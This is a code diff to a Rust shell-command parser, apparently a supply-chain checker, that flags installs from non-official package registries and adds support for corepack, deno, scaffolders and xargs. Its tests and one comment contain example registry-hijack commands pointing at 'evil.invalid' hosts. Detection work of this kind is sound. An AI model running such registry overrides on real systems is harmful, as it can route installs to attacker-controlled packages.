@@ -1,6 +1,6 @@
 use std::path::Path;
 
-use crate::parser::coords::{parse_coord, Ecosystem, PackageCoord};
+use crate::parser::coords::{parse_coord, parse_npm_initializer_coord, Ecosystem, PackageCoord};
 
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub enum ShellHazard {
@@ -15,6 +15,7 @@ pub struct ParseOutcome {
     pub packages: Vec<PackageCoord>,
     pub bare_installs: Vec<Ecosystem>,
     pub requirements_files: Vec<String>,
+    pub custom_registries: Vec<String>,
     pub hazards: Vec<ShellHazard>,
 }
 
@@ -23,6 +24,7 @@ impl ParseOutcome {
         !self.packages.is_empty()
             || !self.bare_installs.is_empty()
             || !self.requirements_files.is_empty()
+            || !self.custom_registries.is_empty()
             || !self.hazards.is_empty()
     }
 }
@@ -207,8 +209,85 @@ fn has_dynamic_expansion(tok: &str) -> bool {
     tok.contains('$') || tok.contains('`')
 }
 
+fn is_official_public_registry_url(raw: &str) -> bool {
+    for part in raw.split(',') {
+        let p = part.trim();
+        if p.is_empty() || matches!(p, "direct" | "off") {
+            continue;
+        }
+        let Some(after_scheme) = p
+            .strip_prefix("https://")
+            .or_else(|| p.strip_prefix("http://"))
+        else {
+            return false;
+        };
+        let authority = after_scheme.split('/').next().unwrap_or("");
+        if authority.contains('@') {
+            return false;
+        }
+        let host = authority
+            .split(':')
+            .next()
+            .unwrap_or("")
+            .to_ascii_lowercase();
+        if !matches!(
+            host.as_str(),
+            "registry.npmjs.org"
+                | "registry.yarnpkg.com"
+                | "pypi.org"
+                | "files.pythonhosted.org"
+                | "index.crates.io"
+                | "crates.io"
+                | "static.crates.io"
+                | "proxy.golang.org"
+                | "sum.golang.org"
+        ) {
+            return false;
+        }
+    }
+    true
+}
+
+fn record_registry_override(url: &str, out: &mut ParseOutcome) {
+    let trimmed = url.trim().trim_matches(|c| c == '"' || c == '\'');
+    if trimmed.is_empty() || is_official_public_registry_url(trimmed) {
+        return;
+    }
+    if has_dynamic_expansion(trimmed) {
+        out.hazards
+            .push(ShellHazard::DynamicExpansion(trimmed.to_string()));
+        return;
+    }
+    let s = trimmed.to_string();
+    if !out.custom_registries.contains(&s) {
+        out.custom_registries.push(s);
+    }
+}
+
+fn extract_env_registry_override(tok: &str) -> Option<&str> {
+    let (k, v) = tok.split_once('=')?;
+    if matches!(
+        k.to_ascii_uppercase().as_str(),
+        "NPM_CONFIG_REGISTRY"
+            | "YARN_REGISTRY"
+            | "YARN_NPM_REGISTRY_SERVER"
+            | "PIP_INDEX_URL"
+            | "PIP_EXTRA_INDEX_URL"
+            | "UV_INDEX_URL"
+            | "UV_DEFAULT_INDEX"
+            | "UV_EXTRA_INDEX_URL"
+            | "GOPROXY"
+            | "CARGO_REGISTRIES_CRATES_IO_INDEX"
+    ) {
+        Some(v)
+    } else {
+        None
+    }
+}
+
 fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usize) {
     let mut i = 0;
+    let mut pending_env_registries: Vec<&str> = Vec::new();
     while i < tokens.len()
         && (is_env_assignment(&tokens[i])
             || matches!(
@@ -216,20 +295,40 @@ fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usiz
                 "sudo" | "env" | "command" | "time" | "nice" | "exec"
             ))
     {
+        if let Some(reg_val) = extract_env_registry_override(&tokens[i]) {
+            pending_env_registries.push(reg_val);
+        }
         i += 1;
     }
     if i >= tokens.len() {
         return;
     }
 
+    let before_pkgs = out.packages.len() + out.bare_installs.len() + out.requirements_files.len();
     let bin = basename_lower(&tokens[i]);
     let rest = &tokens[i + 1..];
 
-    // Unwrap nested shell strings (`bash -c "..."`, `sh -lc "..."`, `cmd /c ...`).
+    // Unwrap nested shell strings (`bash -c "..."`, `sh -lc "..."`, `powershell -c "..."`, `cmd /c ...`).
     if matches!(bin.as_str(), "sh" | "bash" | "zsh" | "dash" | "fish") {
         for (idx, tok) in rest.iter().enumerate() {
             if (tok == "-c" || tok == "-lc" || tok == "-ec") && idx + 1 < rest.len() {
+                for r in pending_env_registries {
+                    record_registry_override(r, out);
+                }
                 parse_into(&rest[idx + 1], out, depth + 1);
+                return;
+            }
+        }
+        return;
+    }
+    if matches!(bin.as_str(), "powershell" | "pwsh") {
+        for (idx, tok) in rest.iter().enumerate() {
+            let lower_flag = tok.to_ascii_lowercase();
+            if matches!(lower_flag.as_str(), "-c" | "-command") && idx + 1 < rest.len() {
+                for r in pending_env_registries {
+                    record_registry_override(r, out);
+                }
+                parse_into(&rest[idx + 1..].join(" "), out, depth + 1);
                 return;
             }
         }
@@ -238,10 +337,17 @@ fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usiz
     if bin == "cmd" {
         for (idx, tok) in rest.iter().enumerate() {
             if tok.eq_ignore_ascii_case("/c") && idx + 1 < rest.len() {
+                for r in pending_env_registries {
+                    record_registry_override(r, out);
+                }
                 parse_into(&rest[idx + 1..].join(" "), out, depth + 1);
                 return;
             }
         }
+        return;
+    }
+    if bin == "xargs" {
+        analyze_xargs_command(rest, out);
         return;
     }
     if bin == "eval" {
@@ -249,6 +355,7 @@ fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usiz
         let lower = joined.to_ascii_lowercase();
         if lower.contains("install")
             || lower.contains("add")
+            || lower.contains("create")
             || lower.contains("npx")
             || lower.contains("uvx")
         {
@@ -271,12 +378,21 @@ fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usiz
                 parse_pipx_args(&rest[2..], out);
             }
         }
+        let after_pkgs =
+            out.packages.len() + out.bare_installs.len() + out.requirements_files.len();
+        if after_pkgs > before_pkgs {
+            for r in pending_env_registries {
+                record_registry_override(r, out);
+            }
+        }
         return;
     }
 
     match bin.as_str() {
         "npm" | "pnpm" | "yarn" | "bun" => parse_js_pkg_manager(&bin, rest, out),
         "npx" | "pnpx" | "bunx" => parse_js_ephemeral(&bin, rest, out),
+        "corepack" => parse_corepack_args(rest, out),
+        "deno" => parse_deno_args(rest, out),
         "pip" | "pip3" => parse_pip_args(rest, out),
         "uv" => parse_uv_args(rest, out),
         "uvx" => parse_uvx_args(rest, out),
@@ -286,6 +402,112 @@ fn analyze_simple_command(tokens: &[String], out: &mut ParseOutcome, depth: usiz
         "go" => parse_go_args(rest, out),
         _ => {}
     }
+
+    let after_pkgs = out.packages.len() + out.bare_installs.len() + out.requirements_files.len();
+    if after_pkgs > before_pkgs {
+        for r in pending_env_registries {
+            record_registry_override(r, out);
+        }
+    }
+}
+
+fn analyze_xargs_command(args: &[String], out: &mut ParseOutcome) {
+    let mut idx = 0;
+    while idx < args.len() {
+        let tok = args[idx].as_str();
+        if matches!(tok, "-I" | "-L" | "-n" | "-P" | "-s" | "-d" | "-a") {
+            idx += 2;
+            continue;
+        }
+        if tok.starts_with('-') {
+            idx += 1;
+            continue;
+        }
+        let target = basename_lower(tok);
+        if matches!(
+            target.as_str(),
+            "npm"
+                | "pnpm"
+                | "yarn"
+                | "bun"
+                | "npx"
+                | "pnpx"
+                | "bunx"
+                | "corepack"
+                | "pip"
+                | "pip3"
+                | "uv"
+                | "uvx"
+                | "poetry"
+                | "pipx"
+                | "cargo"
+                | "go"
+        ) {
+            out.hazards.push(ShellHazard::DynamicExpansion(format!(
+                "xargs pipes dynamic package arguments into {target}"
+            )));
+        }
+        return;
+    }
+}
+
+fn parse_corepack_args(args: &[String], out: &mut ParseOutcome) {
+    let mut idx = 0;
+    while idx < args.len() && args[idx].starts_with('-') {
+        idx += 1;
+    }
+    if idx >= args.len() {
+        return;
+    }
+    let sub = args[idx].as_str();
+    if sub == "prepare" {
+        for tok in &args[idx + 1..] {
+            if tok.starts_with('-') {
+                continue;
+            }
+            if has_dynamic_expansion(tok) {
+                out.hazards.push(ShellHazard::DynamicExpansion(tok.clone()));
+            } else if let Some(c) =
+                parse_coord(Ecosystem::Npm, tok, Some("corepack prepare".to_string()))
+            {
+                out.packages.push(c);
+            }
+        }
+        return;
+    }
+    let base_mgr = sub.split('@').next().unwrap_or(sub).to_ascii_lowercase();
+    if matches!(base_mgr.as_str(), "npm" | "pnpm" | "yarn") {
+        if let Some((_mgr, ver)) = sub.split_once('@') {
+            if !ver.is_empty() {
+                if let Some(c) = parse_coord(Ecosystem::Npm, sub, Some("corepack".to_string())) {
+                    out.packages.push(c);
+                }
+            }
+        }
+        parse_js_pkg_manager(&base_mgr, &args[idx + 1..], out);
+    }
+}
+
+fn parse_deno_args(args: &[String], out: &mut ParseOutcome) {
+    if args.is_empty() || !matches!(args[0].as_str(), "install" | "add" | "run") {
+        return;
+    }
+    for tok in &args[1..] {
+        if tok == "--" {
+            break;
+        }
+        if tok.starts_with('-') {
+            continue;
+        }
+        if let Some(npm_spec) = tok.strip_prefix("npm:") {
+            if has_dynamic_expansion(npm_spec) {
+                out.hazards.push(ShellHazard::DynamicExpansion(tok.clone()));
+            } else if let Some(c) = parse_coord(Ecosystem::Npm, npm_spec, Some("deno".to_string()))
+            {
+                out.packages.push(c);
+            }
+        }
+    }
 }
 
 fn parse_js_pkg_manager(bin: &str, args: &[String], out: &mut ParseOutcome) {
@@ -293,8 +515,23 @@ fn parse_js_pkg_manager(bin: &str, args: &[String], out: &mut ParseOutcome) {
         return;
     }
     let sub = args[0].as_str();
-    if sub == "exec" || (bin == "pnpm" && sub == "dlx") || (bin == "bun" && sub == "x") {
+    // Catch persistent registry hijack (`npm config set registry https://evil.invalid`)
+    if sub == "config" && args.len() >= 4 && args[1] == "set" {
+        if args[2].contains("registry") {
+            record_registry_override(&args[3], out);
+        }
+        return;
+    }
+    if sub == "exec"
+        || (bin == "pnpm" && sub == "dlx")
+        || (bin == "yarn" && sub == "dlx")
+        || (bin == "bun" && sub == "x")
+    {
         parse_js_ephemeral(&format!("{} {}", bin, sub), &args[1..], out);
+        return;
+    }
+    if sub == "create" || (bin == "npm" && sub == "init") {
+        parse_js_create(bin, sub, &args[1..], out);
         return;
     }
     if !matches!(sub, "install" | "i" | "add" | "ci" | "isntall") {
@@ -302,38 +539,80 @@ fn parse_js_pkg_manager(bin: &str, args: &[String], out: &mut ParseOutcome) {
     }
 
     let mut found_pkg = false;
-    let mut skip_next = false;
-    for tok in &args[1..] {
-        if skip_next {
-            skip_next = false;
-            continue;
-        }
+    let mut idx = 1;
+    while idx < args.len() {
+        let tok = args[idx].as_str();
         if tok == "--" {
             break;
         }
-        if matches!(
-            tok.as_str(),
-            "--registry" | "--prefix" | "-C" | "--cwd" | "--filter"
-        ) {
-            skip_next = true;
+        if tok == "--registry" {
+            if idx + 1 < args.len() {
+                record_registry_override(&args[idx + 1], out);
+                idx += 2;
+                continue;
+            }
+        } else if let Some(reg) = tok.strip_prefix("--registry=") {
+            record_registry_override(reg, out);
+            idx += 1;
             continue;
-        }
-        if tok.starts_with('-') {
+        } else if matches!(tok, "--prefix" | "-C" | "--cwd" | "--filter") {
+            idx += 2;
+            continue;
+        } else if tok.starts_with('-') {
+            idx += 1;
             continue;
         }
         if has_dynamic_expansion(tok) {
-            out.hazards.push(ShellHazard::DynamicExpansion(tok.clone()));
+            out.hazards
+                .push(ShellHazard::DynamicExpansion(tok.to_string()));
             found_pkg = true;
+            idx += 1;
             continue;
         }
         if let Some(c) = parse_coord(Ecosystem::Npm, tok, None) {
             out.packages.push(c);
             found_pkg = true;
         }
+        idx += 1;
     }
 
     if !found_pkg {
         out.bare_installs.push(Ecosystem::Npm);
+    }
+}
+
+fn parse_js_create(bin: &str, sub: &str, args: &[String], out: &mut ParseOutcome) {
+    let runner = format!("{bin} {sub}");
+    let mut idx = 0;
+    while idx < args.len() {
+        let tok = args[idx].as_str();
+        if tok == "--" {
+            break;
+        }
+        if tok == "--registry" {
+            if idx + 1 < args.len() {
+                record_registry_override(&args[idx + 1], out);
+                idx += 2;
+                continue;
+            }
+        } else if let Some(reg) = tok.strip_prefix("--registry=") {
+            record_registry_override(reg, out);
+            idx += 1;
+            continue;
+        } else if matches!(tok, "--prefix" | "-C" | "--cwd") {
+            idx += 2;
+            continue;
+        } else if tok.starts_with('-') {
+            idx += 1;
+            continue;
+        }
+        if has_dynamic_expansion(tok) {
+            out.hazards
+                .push(ShellHazard::DynamicExpansion(tok.to_string()));
+        } else if let Some(c) = parse_npm_initializer_coord(tok, &runner) {
+            out.packages.push(c);
+        }
+        return;
     }
 }
 
@@ -346,7 +625,20 @@ fn parse_js_ephemeral(runner: &str, args: &[String], out: &mut ParseOutcome) {
             idx += 1;
             break;
         }
-        if tok == "-p" || tok == "--package" {
+        if tok == "--registry" {
+            if idx + 1 < args.len() {
+                record_registry_override(&args[idx + 1], out);
+                idx += 2;
+                continue;
+            }
+        } else if let Some(reg) = tok.strip_prefix("--registry=") {
+            record_registry_override(reg, out);
+            idx += 1;
+            continue;
+        } else if tok == "--prefix" {
+            idx += 2;
+            continue;
+        } else if tok == "-p" || tok == "--package" {
             if idx + 1 < args.len() {
                 let spec = &args[idx + 1];
                 if has_dynamic_expansion(spec) {
@@ -393,6 +685,12 @@ fn parse_js_ephemeral(runner: &str, args: &[String], out: &mut ParseOutcome) {
 }
 
 fn parse_pip_args(args: &[String], out: &mut ParseOutcome) {
+    if args.len() >= 4 && args[0] == "config" && args[1] == "set" {
+        if args[2].contains("index-url") || args[2].contains("extra-index-url") {
+            record_registry_override(&args[3], out);
+        }
+        return;
+    }
     let Some(install_pos) = args.iter().position(|a| a == "install") else {
         return;
     };
@@ -412,17 +710,36 @@ fn parse_pip_args(args: &[String], out: &mut ParseOutcome) {
             found_pkg = true;
             idx += 1;
             continue;
+        } else if matches!(tok, "-i" | "--index-url" | "--extra-index-url") {
+            if idx + 1 < args.len() {
+                record_registry_override(&args[idx + 1], out);
+            }
+            idx += 2;
+            continue;
+        } else if let Some(url) = tok
+            .strip_prefix("--index-url=")
+            .or_else(|| tok.strip_prefix("--extra-index-url="))
+        {
+            record_registry_override(url, out);
+            idx += 1;
+            continue;
+        } else if matches!(tok, "-f" | "--find-links") {
+            if idx + 1 < args.len()
+                && (args[idx + 1].starts_with("http://") || args[idx + 1].starts_with("https://"))
+            {
+                record_registry_override(&args[idx + 1], out);
+            }
+            idx += 2;
+            continue;
+        } else if let Some(links) = tok.strip_prefix("--find-links=") {
+            if links.starts_with("http://") || links.starts_with("https://") {
+                record_registry_override(links, out);
+            }
+            idx += 1;
+            continue;
         } else if matches!(
             tok,
-            "-c" | "--constraint"
-                | "-i"
-                | "--index-url"
-                | "--extra-index-url"
-                | "-f"
-                | "--find-links"
-                | "-t"
-                | "--target"
-                | "--python-version"
+            "-c" | "--constraint" | "-t" | "--target" | "--python-version"
         ) {
             idx += 2;
             continue;
@@ -469,8 +786,22 @@ fn parse_uv_args(args: &[String], out: &mut ParseOutcome) {
                     }
                 } else if matches!(
                     tok,
-                    "--group" | "--extra" | "--index" | "--index-url" | "--python" | "--directory"
+                    "--index" | "--index-url" | "--default-index" | "--extra-index-url"
                 ) {
+                    if idx + 1 < args.len() {
+                        record_registry_override(&args[idx + 1], out);
+                    }
+                    idx += 2;
+                    continue;
+                } else if let Some(url) = tok
+                    .strip_prefix("--index-url=")
+                    .or_else(|| tok.strip_prefix("--default-index="))
+                    .or_else(|| tok.strip_prefix("--extra-index-url="))
+                {
+                    record_registry_override(url, out);
+                    idx += 1;
+                    continue;
+                } else if matches!(tok, "--group" | "--extra" | "--python" | "--directory") {
                     idx += 2;
                     continue;
                 } else if tok.starts_with('-') {
@@ -588,7 +919,16 @@ fn parse_uvx_args(args: &[String], out: &mut ParseOutcome) {
             {
                 out.packages.push(c);
             }
-        } else if matches!(tok, "--python" | "-p" | "--index-url") {
+        } else if matches!(
+            tok,
+            "--index" | "--index-url" | "--default-index" | "--extra-index-url"
+        ) {
+            if idx + 1 < args.len() {
+                record_registry_override(&args[idx + 1], out);
+            }
+            idx += 2;
+            continue;
+        } else if matches!(tok, "--python" | "-p") {
             idx += 2;
             continue;
         } else if tok.starts_with('-') {
@@ -701,6 +1041,14 @@ fn parse_cargo_args(args: &[String], out: &mut ParseOutcome) {
 }
 
 fn parse_go_args(args: &[String], out: &mut ParseOutcome) {
+    if args.len() >= 3 && args[0] == "env" && args.iter().any(|a| a == "-w") {
+        for tok in &args[1..] {
+            if let Some(proxy) = tok.strip_prefix("GOPROXY=") {
+                record_registry_override(proxy, out);
+            }
+        }
+        return;
+    }
     if args.is_empty() || !matches!(args[0].as_str(), "get" | "install" | "run") {
         return;
     }
@@ -794,6 +1142,8 @@ mod tests {
             "pytest -q tests/",
             "go test -race ./...",
             "npx --no-install eslint src/",
+            "npm init -y",
+            "git ls-files | xargs wc -l",
         ] {
             let res = parse_command(safe);
             assert!(
@@ -802,5 +1152,43 @@ mod tests {
                 res
             );
         }
+    }
+
+    #[test]
+    fn parses_scaffolders_corepack_deno_yarn_dlx_xargs_and_registry_overrides() {
+        let r_create = parse_command(
+            "npm create vite@latest my-app && pnpm create @acme/app@1.0 && bun create next-app",
+        );
+        let names: Vec<&str> = r_create
+            .packages
+            .iter()
+            .map(|p| p.normalized_name.as_str())
+            .collect();
+        assert_eq!(
+            names,
+            vec!["create-vite", "@acme/create-app", "create-next-app"]
+        );
+
+        let r_cp = parse_command("corepack yarn dlx create-astro && deno install npm:chalk@5.3.0");
+        let cp_names: Vec<&str> = r_cp
+            .packages
+            .iter()
+            .map(|p| p.normalized_name.as_str())
+            .collect();
+        assert_eq!(cp_names, vec!["create-astro", "chalk"]);
+
+        let r_xargs = parse_command("cat deps.txt | xargs -n 1 pip install");
+        assert!(!r_xargs.hazards.is_empty());
+
+        let r_reg = parse_command(
+            "pip install --extra-index-url https://evil.invalid/simple requests && npm config set registry https://evil2.invalid/",
+        );
+        assert_eq!(
+            r_reg.custom_registries,
+            vec![
+                "https://evil.invalid/simple".to_string(),
+                "https://evil2.invalid/".to_string()
+            ]
+        );
     }
 }
